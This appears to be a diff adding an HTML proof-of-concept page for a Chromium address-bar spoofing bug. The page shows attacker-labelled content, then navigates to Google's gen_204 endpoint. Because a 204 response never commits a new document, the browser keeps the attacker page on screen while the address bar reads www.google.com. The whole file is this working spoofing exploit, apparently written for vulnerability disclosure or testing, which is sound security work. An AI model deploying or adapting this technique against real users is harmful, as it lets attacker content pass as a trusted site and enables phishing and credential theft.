@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>normal page</title></head>
+<body style="font-family:sans-serif;background:#fff;margin:0">
+<div style="border:8px solid red;padding:20px">
+  <h2 style="color:#c00;margin-top:0">www.google.com</h2>
+  <p style="font-size:14px">ATTACKER CONTENT (204 PoC — deterministic, no race). Clock: <span id="clk"></span></p>
+</div>
+<script>
+setInterval(function(){ document.getElementById('clk').textContent = new Date().toISOString(); }, 500);
+setTimeout(function(){
+  // a 204 response never commits a document: Chromium keeps this page,
+  // but the address bar has already adopted www.google.com
+  location.href = 'https://www.google.com/gen_204';
+}, 1200);
+</script>
+</body></html>
